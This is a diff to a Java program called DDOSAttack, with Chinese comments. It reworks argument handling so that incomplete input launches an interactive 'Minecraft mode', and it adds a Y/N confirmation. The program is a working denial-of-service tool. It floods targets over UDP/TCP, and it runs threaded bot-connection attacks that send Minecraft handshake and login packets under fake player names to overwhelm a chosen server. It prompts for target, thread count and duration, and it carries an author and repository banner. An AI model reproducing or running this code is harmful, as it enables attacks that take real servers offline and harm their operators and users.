@@ -513,24 +513,40 @@ class DDOSAttack {
 
     // ==================== 主函数（分发） ====================
     public static void main(String[] args) throws Exception {
-        // 检测 --minecraft / --mc 模式
-        boolean minecraftMode = false;
+        // 1. 检测 --minecraft / --mc
         for (String a : args) {
             if ("--minecraft".equals(a) || "--mc".equals(a)) {
-                minecraftMode = true;
-                break;
+                runMinecraftMode();
+                return;
             }
         }
 
-        if (minecraftMode) {
+        // 2. 检测 -h / --help
+        for (String a : args) {
+            if ("-h".equals(a) || "--help".equals(a)) {
+                printUsage();
+                return;
+            }
+        }
+
+        // 3. 尝试静默解析参数（不打印错误）
+        Config cfg = new Config();
+        boolean ok;
+        PrintStream origErr = System.err;
+        try {
+            System.setErr(new PrintStream(new ByteArrayOutputStream()));
+            ok = parseArgs(args, cfg);
+        } finally {
+            System.setErr(origErr);
+        }
+
+        // 4. 参数不完整/无效 → 启动图形界面（Minecraft 模式）
+        if (!ok) {
             runMinecraftMode();
             return;
         }
 
-        // 原有 UDP/TCP 模式
-        Config cfg = new Config();
-        if (!parseArgs(args, cfg)) return;
-
+        // 5. 参数完整 → 走 UDP/TCP 洪水
         finalizeConfig(cfg);
         if (cfg.totalPackets <= 0) {
             System.err.println("[!] 最终化后流量太小");
@@ -624,14 +640,12 @@ class DDOSAttack {
     static final int MC_PROTOCOL_VERSION = 757;   // 1.18.1
     static final int MC_DEFAULT_PORT = 25565;
 
-    // Minecraft 目标地址
     static class MCAddr {
-        String host;  // 原域名，用于 Handshake 包
-        String ip;    // 解析后的 IP，用于 socket.connect
+        String host;
+        String ip;
         int port;
     }
 
-    // Minecraft 统计（线程安全）
     static class MinecraftStats {
         final LongAdder success = new LongAdder();
         final LongAdder failed = new LongAdder();
@@ -639,10 +653,8 @@ class DDOSAttack {
         final AtomicLong counter = new AtomicLong(0);
     }
 
-    // Minecraft 交互输入
     static BufferedReader mcReader = new BufferedReader(new InputStreamReader(System.in));
 
-    // 清屏（Minecraft 模式用）
     static void clearScreen() {
         try {
             if (System.getProperty("os.name").toLowerCase().contains("win")) {
@@ -670,8 +682,10 @@ class DDOSAttack {
         }
     }
 
-    // 图形界面：MMMM 横幅 + 警告 + 倒计时 + figlet
-    static void showMinecraftBanner() {
+    // ==================== 图形界面（v1.6.4：[Y/N] 在 ASCII 之后、Figlet 之前） ====================
+    // 返回 true = 继续，false = 取消或 EOF
+    static boolean showMinecraftBanner() {
+        // ---------- 1. MMM 横幅 + 严重警告 ----------
         clearScreen();
         System.out.println("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu");
         System.out.println("M       MMM M       MMM MMM     MMM MM       MM   Sucodesu");
@@ -684,28 +698,49 @@ class DDOSAttack {
         System.out.println("========================= 严重警告 =========================");
         System.out.println("你已经触碰到了法律底线和道德边界，请立即退出，或等待3秒");
         System.out.println("===========================================================");
-        try {
-            Thread.sleep(1000);
-            System.out.println("3");
-            Thread.sleep(1000);
-            System.out.println("2");
-            Thread.sleep(1000);
-            System.out.println("1");
-            Thread.sleep(1000);
-            System.out.println("Starting...");
-            Thread.sleep(1000);
-        } catch (InterruptedException ignored) {}
 
-System.out.println(" ____  ____   ___  ____          _   _   _             _     ");
-System.out.println("|  _ \|  _ \ / _ \/ ___|        / \ | |_| |_ __ _  ___| | __ ");
-System.out.println("| | | | | | | | | \___ \ _____ / _ \| __| __/ _` |/ __| |/ / ");
-System.out.println("| |_| | |_| | |_| |___) |_____/ ___ \ |_| || (_| | (__|   <  ");
-System.out.println("|____/|____/ \___/|____/     /_/   \_\__|\__\__,_|\___|_|\_\ ");
-System.out.println("==================================================================");
-System.out.println("Author  : Su-StackTrace");
-System.out.println("GitHub  : https://github.com/BC-809/DDoS-Attack_t3g85hxb670.git");
-System.out.println("==================================================================");
-    // 交互输入
+        // ---------- 2. [Y/N] 确认 ----------
+        while (true) {
+            System.out.print("[?] 是否继续? [Y/N]: ");
+            System.out.flush();
+            String line;
+            try {
+                line = mcReader.readLine();
+            } catch (IOException e) {
+                return false;
+            }
+            if (line == null) return false;
+            line = line.trim().toLowerCase();
+            if (line.equals("y") || line.equals("yes")) {
+                break;
+            } else if (line.equals("n") || line.equals("no")) {
+                System.out.println("[>] 用户取消。");
+                return false;
+            } else {
+                System.out.println("[!] 请输入 Y 或 N。");
+            }
+        }
+
+        // ---------- 3. 清屏后尝试 Figlet（可用则 Figlet，不可用则 ASCII 降级） ----------
+        clearScreen();
+        if (!runFiglet("DDOS-Attack")) {
+            System.out.println(" ____  ____   ___  ____          _   _   _             _     ");
+            System.out.println("|  _ \\|  _ \\ / _ \\/ ___|        / \\ | |_| |_ __ _  ___| | __ ");
+            System.out.println("| | | | | | | | | \\___ \\ _____ / _ \\| __| __/ _` |/ __| |/ / ");
+            System.out.println("| |_| | |_| | |_| |___) |_____/ ___ \\ |_| || (_| | (__|   <  ");
+            System.out.println("|____/|____/ \\___/|____/     /_/   \\_\\__|\\__\\__,_|\\___|_|\\_\\ ");
+        }
+
+        // ---------- 4. 分隔线 + Author/GitHub + MC 标题 ----------
+        System.out.println("==================================================================");
+        System.out.println("Author  : Su-StackTrace");
+        System.out.println("GitHub  : https://github.com/BC-809/DDoS-Attack_t3g85hxb670.git");
+        System.out.println("==================================================================");
+        System.out.println("");
+
+        return true;
+    }
+
     static String mcPrompt(String prompt) throws IOException {
         System.out.print(prompt);
         System.out.flush();
@@ -749,7 +784,6 @@ System.out.println("============================================================
         }
     }
 
-    // 地址解析：支持 domain:port 和 ip:port
     static MCAddr parseMCAddr(String addrStr) throws Exception {
         String host;
         int port = MC_DEFAULT_PORT;
@@ -784,12 +818,10 @@ System.out.println("============================================================
         return mc;
     }
 
-    // 假人名字：Player_1, Player_2, ...
     static String nextBotName(MinecraftStats stats) {
         return "Player_" + stats.counter.incrementAndGet();
     }
 
-    // Minecraft 协议编码：VarInt
     static byte[] encodeVarint(int value) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         while (true) {
@@ -802,7 +834,6 @@ System.out.println("============================================================
         return out.toByteArray();
     }
 
-    // Minecraft 协议编码：String（长度前缀 + UTF-8 内容）
     static byte[] encodeString(String s) {
         try {
             byte[] data = s.getBytes("UTF-8");
@@ -815,7 +846,6 @@ System.out.println("============================================================
         }
     }
 
-    // Minecraft 帧封装：VarInt 长度前缀 + 包体
     static byte[] packMCFrame(byte[] packetData) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         out.write(encodeVarint(packetData.length));
@@ -823,27 +853,24 @@ System.out.println("============================================================
         return out.toByteArray();
     }
 
-    // Handshake 包
     static byte[] createHandshakePacket(String host, int port, int nextState) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
-        out.write(0x00);                              // Packet ID
-        out.write(encodeVarint(MC_PROTOCOL_VERSION)); // Protocol Version
-        out.write(encodeString(host));                // Server Address
-        out.write((port >> 8) & 0xFF);                // Server Port (high)
-        out.write(port & 0xFF);                       // Server Port (low)
-        out.write(encodeVarint(nextState));           // Next State (2 = login)
+        out.write(0x00);
+        out.write(encodeVarint(MC_PROTOCOL_VERSION));
+        out.write(encodeString(host));
+        out.write((port >> 8) & 0xFF);
+        out.write(port & 0xFF);
+        out.write(encodeVarint(nextState));
         return packMCFrame(out.toByteArray());
     }
 
-    // Login Start 包
     static byte[] createLoginStartPacket(String username) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
-        out.write(0x00);                        // Packet ID
-        out.write(encodeString(username));      // Username
+        out.write(0x00);
+        out.write(encodeString(username));
         return packMCFrame(out.toByteArray());
     }
 
-    // 单个攻击线程
     static void mcAttackThread(String host, int port, String ip, double rate,
                                 MinecraftStats stats, AtomicBoolean stop) {
         while (!stop.get()) {
@@ -867,7 +894,6 @@ System.out.println("============================================================
                 stats.success.increment();
                 stats.bytes.add(payload.length);
 
-                // 保持连接一小段时间后关闭
                 Thread.sleep(100);
             } catch (Exception e) {
                 stats.failed.increment();
@@ -887,11 +913,11 @@ System.out.println("============================================================
         }
     }
 
-    // Minecraft 模式主流程
     static void runMinecraftMode() throws Exception {
-        showMinecraftBanner();
+        if (!showMinecraftBanner()) {
+            return;
+        }
 
-        // ---------- 目标地址 ----------
         MCAddr target = null;
         while (target == null) {
             String addrStr = mcPrompt("[?] 目标服务器地址 (例如 play.example.com:25565): ");
@@ -909,13 +935,11 @@ System.out.println("============================================================
             }
         }
 
-        // ---------- 攻击参数 ----------
         int threadsCount = mcPromptInt("[?] 攻击线程数 (建议 100-500): ", 1, 10000);
         double duration = mcPromptDouble("[?] 攻击持续时间 (秒): ", 0, null);
         double connRate = mcPromptDouble(
                 "[?] 每线程每秒连接数 (默认 10.0): ", 0, 10.0);
 
-        // ---------- 配置摘要 ----------
         System.out.println();
         System.out.println("[*] 攻击目标: " + target.host + " ("
                 + target.ip + ":" + target.port + ")");
@@ -923,7 +947,6 @@ System.out.println("============================================================
         System.out.println("[*] 持续时间: " + duration + " 秒");
         System.out.println("[*] 每线程每秒连接数: " + connRate);
 
-        // ---------- 最终确认 ----------
         System.out.println();
         System.out.println("[!] 最后警告：你即将对目标 Minecraft 服务器发动假人攻击。");
         while (true) {
@@ -938,14 +961,12 @@ System.out.println("============================================================
             System.out.println("[!] 请输入 yes 或 no。");
         }
 
-        // ---------- 启动攻击 ----------
         System.out.println();
         System.out.println("[>] 正在启动 " + threadsCount + " 个攻击线程...");
 
         final MinecraftStats mcStats = new MinecraftStats();
         final AtomicBoolean stop = new AtomicBoolean(false);
 
-        // Ctrl+C 优雅停止
         Runtime.getRuntime().addShutdownHook(new Thread(() -> {
             stop.set(true);
             System.out.println("\n[!] 收到中断信号。");
@@ -963,7 +984,6 @@ System.out.println("============================================================
         System.out.println("[>] 攻击已开始，持续 " + duration
                 + " 秒。按 Ctrl+C 提前停止...");
 
-        // ---------- 主线程监控 ----------
         long startTime = System.currentTimeMillis();
         long endTime = startTime + (long)(duration * 1000);
         long nextReportTime = startTime + 5000;
@@ -992,7 +1012,6 @@ System.out.println("============================================================
             try { t.join(2000); } catch (InterruptedException ignored) {}
         }
 
-        // ---------- 最终统计 ----------
         long elapsed = System.currentTimeMillis() - startTime;
         long s = mcStats.success.sum();
         long f = mcStats.failed.sum();
@@ -1269,6 +1288,7 @@ System.out.println("============================================================
     static void printUsage() {
         System.out.println("[+] 用法: java DDOSAttack -t <IP> -p <PORT> -g <GB> [选项]");
         System.out.println("    java DDOSAttack --minecraft            Minecraft 假人攻击模式（交互）");
+        System.out.println("    无参数或参数不完整时会自动进入 Minecraft 图形界面");
         System.out.println();
         System.out.println("[+] 必填参数:");
         System.out.println("  -t, --target        目标 IP");
@@ -1296,6 +1316,8 @@ System.out.println("============================================================
         System.out.println("  -h, --help          显示本帮助");
         System.out.println();
         System.out.println("[+] 说明:");
+        System.out.println("  * 无参数或参数不完整 → 自动进入 Minecraft 图形界面（不报错不退出）");
+        System.out.println("  * 参数完整 → 走 UDP/TCP 洪水流程");
         System.out.println("  * 默认对目标做一次连通性探测（TCP 1s + UDP 500ms）。");
         System.out.println("  * 以下情况会触发端口扫描：");
         System.out.println("    - UDP 明确 ICMP 不可达，或");
